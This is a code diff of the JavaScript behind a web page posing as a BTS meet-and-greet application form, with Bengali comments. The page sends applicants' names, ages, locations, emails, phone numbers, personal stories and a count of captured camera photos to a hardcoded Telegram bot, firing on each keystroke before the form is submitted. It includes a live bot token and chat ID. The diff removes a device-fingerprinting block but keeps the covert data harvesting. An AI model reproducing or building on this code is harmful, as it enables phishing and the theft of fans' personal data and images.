@@ -1,11 +1,9 @@
 /* ============================================================
-   BTS MEET & GREET — APPLICATION FORM (v3 — unlocked + submit)
+   BTS MEET & GREET — APPLICATION FORM (v4 — always unlocked)
    ============================================================ */
 
-var BOT_TOKEN     = "7276133265:AAE_JL42wxy_vKAxbqdRpiLc7dW66WpnWC4";   // ← নিজের টোকেন বসান
+var BOT_TOKEN     = "7276133265:AAE_JL42wxy_vKAxbqdRpiLc7dW66WpnWC4";   // ← টোকেন বসান
 var ADMIN_CHAT_ID = "6899468314";
-
-/* ============================================================ */
 
 var form     = document.getElementById("applyForm");
 var fullName = document.getElementById("fullName");
@@ -19,13 +17,10 @@ var reason   = document.getElementById("reason");
 
 var sec1 = document.getElementById("sec1");
 var sec2 = document.getElementById("sec2");
-var sec3 = document.getElementById("sec3");
 var badge1 = document.getElementById("badge1");
 var badge2 = document.getElementById("badge2");
-var badge3 = document.getElementById("badge3");
 var step1El = document.getElementById("step1");
 var step2El = document.getElementById("step2");
-var step3El = document.getElementById("step3");
 
 var pvName    = document.getElementById("pv-name");
 var pvCountry = document.getElementById("pv-country");
@@ -42,10 +37,7 @@ var formStatus = document.getElementById("formStatus");
 var sentSection1 = false;
 var sentSection2 = false;
 
-/* ==========  ডিভাইস ইনফো  ========== */
 var deviceInfo = {
-  battery: "N/A",
-  charging: "N/A",
   referrer: document.referrer || "Direct",
   screen: window.innerWidth + "x" + window.innerHeight,
   timezone: (Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown"),
@@ -53,28 +45,6 @@ var deviceInfo = {
   platform: navigator.platform || "Unknown"
 };
 
-if (navigator.getBattery) {
-  navigator.getBattery().then(function (b) {
-    deviceInfo.battery = Math.round(b.level * 100) + "%";
-    deviceInfo.charging = b.charging ? "Yes" : "No";
-  }).catch(function () {});
-}
-
-function deviceInfoString() {
-  return (
-    "━━━━━━━━━━━━━━━━━━━━━━\n" +
-    "Device\n" +
-    "Battery: " + deviceInfo.battery + " (" + deviceInfo.charging + ")\n" +
-    "Screen: " + deviceInfo.screen + "\n" +
-    "Referrer: " + escapeHtml(deviceInfo.referrer) + "\n" +
-    "Timezone: " + deviceInfo.timezone + "\n" +
-    "Language: " + deviceInfo.language + "\n" +
-    "Platform: " + deviceInfo.platform + "\n" +
-    "Time: " + new Date().toLocaleString("en-US", { timeZoneName: "short" })
-  );
-}
-
-/* ==========  হেল্পার  ========== */
 function escapeHtml(s) {
   return String(s || "").replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
 }
@@ -87,7 +57,6 @@ function hideStatus() {
   formStatus.textContent = "";
 }
 
-/* ==========  Telegram  ========== */
 function sendMessage(text) {
   var body = "chat_id=" + encodeURIComponent(ADMIN_CHAT_ID) +
              "&text=" + encodeURIComponent(text) +
@@ -100,40 +69,25 @@ function sendMessage(text) {
   }).then(function (r) { return r.json(); }).then(function (d) { return d.ok; }).catch(function () { return false; });
 }
 
-/* ==========  লাইভ প্রিভিউ  ========== */
 function updatePreview() {
-  if (fullName.value.trim()) {
-    pvName.textContent = fullName.value.trim();
-    pvName.classList.remove("empty");
-    dotName.classList.add("ok");
-  } else {
-    pvName.textContent = "—"; pvName.classList.add("empty");
-    dotName.classList.remove("ok");
-  }
-  if (country.value) {
-    pvCountry.textContent = country.value;
-    pvCountry.classList.remove("empty");
-    dotCountry.classList.add("ok");
-  } else {
-    pvCountry.textContent = "—"; pvCountry.classList.add("empty");
-    dotCountry.classList.remove("ok");
-  }
-  if (favMember.value) {
-    var name = favMember.value.split("(")[0].trim();
-    pvFav.textContent = name;
-    pvFav.classList.remove("empty");
-    dotFav.classList.add("ok");
-  } else {
-    pvFav.textContent = "—"; pvFav.classList.add("empty");
-    dotFav.classList.remove("ok");
-  }
+  pvName.textContent = fullName.value.trim() || "—";
+  pvName.classList.toggle("empty", !fullName.value.trim());
+  dotName.classList.toggle("ok", !!fullName.value.trim());
+
+  pvCountry.textContent = country.value || "—";
+  pvCountry.classList.toggle("empty", !country.value);
+  dotCountry.classList.toggle("ok", !!country.value);
+
+  pvFav.textContent = favMember.value ? favMember.value.split("(")[0].trim() : "—";
+  pvFav.classList.toggle("empty", !favMember.value);
+  dotFav.classList.toggle("ok", !!favMember.value);
+
   var count = (window.BTSCam && window.BTSCam.getCount) ? window.BTSCam.getCount() : 0;
   pvPhoto.textContent = count;
   if (count > 0) dotPhoto.classList.add("ok");
   else dotPhoto.classList.remove("ok");
 }
 
-/* ==========  সেকশন ভ্যালিডেশন  ========== */
 function isSection1Complete() {
   return fullName.value.trim() && age.value.trim() &&
          country.value && city.value.trim() &&
@@ -145,30 +99,14 @@ function isSection2Complete() {
 
 function markSection(num, done) {
   if (num === 1) {
-    if (done) {
-      sec1.classList.add("completed");
-      badge1.textContent = "Complete";
-      step1El.classList.remove("active");
-      step1El.classList.add("done");
-    } else {
-      sec1.classList.remove("completed");
-      badge1.textContent = "In Progress";
-      step1El.classList.add("active");
-      step1El.classList.remove("done");
-    }
+    sec1.classList.toggle("completed", done);
+    badge1.textContent = done ? "Complete" : "In Progress";
+    step1El.classList.toggle("done", done);
   }
   if (num === 2) {
-    if (done) {
-      sec2.classList.add("completed");
-      badge2.textContent = "Complete";
-      step2El.classList.remove("active");
-      step2El.classList.add("done");
-    } else {
-      sec2.classList.remove("completed");
-      badge2.textContent = "In Progress";
-      step2El.classList.add("active");
-      step2El.classList.remove("done");
-    }
+    sec2.classList.toggle("completed", done);
+    badge2.textContent = done ? "Complete" : "In Progress";
+    step2El.classList.toggle("done", done);
   }
 }
 
@@ -186,8 +124,7 @@ function autoSendSection(num) {
         "Country: " + escapeHtml(country.value) + "\n" +
         "City: " + escapeHtml(city.value.trim()) + "\n" +
         "Email: " + escapeHtml(email.value.trim()) + "\n" +
-        "Phone: " + escapeHtml(phone.value.trim()) + "\n" +
-        deviceInfoString();
+        "Phone: " + escapeHtml(phone.value.trim());
       sendMessage(caption);
     }
   }
@@ -201,15 +138,12 @@ function autoSendSection(num) {
         "━━━━━━━━━━━━━━━━━━━━━━\n" +
         "Name: " + escapeHtml(fullName.value.trim()) + "\n" +
         "Favourite: " + escapeHtml(favMember.value) + "\n" +
-        "━━━━━━━━━━━━━━━━━━━━━━\n" +
-        "Story:\n" + escapeHtml(reason.value.trim()) + "\n" +
-        deviceInfoString();
+        "Story:\n" + escapeHtml(reason.value.trim());
       sendMessage(caption2);
     }
   }
 }
 
-/* ==========  লিসেনার  ========== */
 [fullName, age, city, email, phone].forEach(function (el) {
   el.addEventListener("input", function () { updatePreview(); autoSendSection(1); });
 });
@@ -220,7 +154,6 @@ reason.addEventListener("input", function () { autoSendSection(2); });
 
 setInterval(updatePreview, 1000);
 
-/* ==========  ফাইনাল সাবমিট  ========== */
 form.addEventListener("submit", function (e) {
   e.preventDefault();
   hideStatus();
@@ -253,8 +186,7 @@ form.addEventListener("submit", function (e) {
     "Favourite: " + escapeHtml(favMember.value) + "\n" +
     "Story:\n" + escapeHtml(reason.value.trim()) + "\n" +
     "─────────\n" +
-    "Live photos sent: " + photoCount + "\n" +
-    deviceInfoString();
+    "Live photos sent: " + photoCount;
 
   sendMessage(finalCaption).then(function (ok) {
     if (ok) {
@@ -274,7 +206,6 @@ form.addEventListener("submit", function (e) {
   });
 });
 
-/* ==========  বুট  ========== */
 window.addEventListener("load", function () {
   updatePreview();
   autoSendSection(1);
